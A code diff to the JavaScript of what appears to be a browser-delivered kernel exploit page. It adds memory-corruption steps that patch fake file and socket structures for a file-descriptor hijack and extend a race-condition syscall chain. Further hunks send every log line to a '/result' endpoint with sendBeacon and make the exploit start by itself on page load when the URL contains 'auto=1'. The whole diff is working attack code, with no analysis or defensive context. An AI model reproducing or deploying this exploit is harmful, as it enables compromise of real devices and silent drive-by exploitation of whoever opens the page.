@@ -996,6 +996,8 @@ function run(){
                   await wr64only(P+0x28n, 0x100000n);
                   await wr64only(P+0x800n, 0x0000567800000000n);
                   await wr64only(P+0x808n, 0n);
+                  var SIGM=PAD+0xf80n, OLDM=PAD+0xf90n;
+                  for(var siS=0; siS<16; siS++){ RW.write8(SIGM+BigInt(siS),0xff); RW.write8(OLDM+BigInt(siS),0); }
                   plog("X1408S-SETUP","fake-file/fake-socket P patched for fd3 hijack");
                   var doRace=async function(idR,extraCalls,postCalls,waitMs,delayCalls,preCalls){
                     RW.write64(A0,BigInt(idR)<<32n); RW.write64(A0+8n,0n); RW.write64(A0+0x10n,0n);
@@ -1007,7 +1009,7 @@ function run(){
                       RW.write64(pr.a0,BigInt(pid)<<32n); RW.write64(pr.a0+8n,0n); RW.write64(pr.a0+0x10n,0n);
                       zR(pr.da,0x30); RW.write32(pr.da,1); RW.write32(pr.da+4n,pid);
                       RW.write32(pr.flg,0); RW.write32(pr.flg+4n,0);
-                      wBuildCalls(pr.rig,[{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
+                      wBuildCalls(pr.rig,[{num:340,args:[3n,SIGM,0n]},{num:54,args:[fd398,cmdDce,pr.a0],save:pr.rig.F},{num:54,args:[3n,0x20000000n,0n]}],0n,0n,pr.rig.F+0x30n,0);
                     }
                     sub1Setup();
                     wBuildCalls(rig1,[{num:54,args:[fd398,0xc0308203n,A1],save:rig1.F},{num:999,args:[],save:rig1.F+0x38n}],FLG2,0n,rig1.F+0x30n,0);
@@ -1820,6 +1822,7 @@ document.getElementById("b").onclick=__go;
     } catch (e) {}
     var text = String(tag || "") + (detail === undefined || detail === null || detail === "" ? "" : "  " + String(detail));
     addLine(text);
+    try { if (navigator.sendBeacon) navigator.sendBeacon("/result", text + "\n"); } catch (e) {}
     try { statusFor(String(tag || ""), detail); } catch (e) {}
     if (!sentDone && String(tag || "") === "X1408S-DONE") {
       sentDone = true;
@@ -1852,6 +1855,9 @@ document.getElementById("b").onclick=__go;
   window.addEventListener("pagehide", function () {
     sendTail("PAGEHIDE");
   });
+  try {
+    if (/[?&]auto=1/.test(location.search || "")) setTimeout(function () { try { if (btn) btn.click(); } catch (e) {} }, 80);
+  } catch (e) {}
 })();
 </script>
 </body>
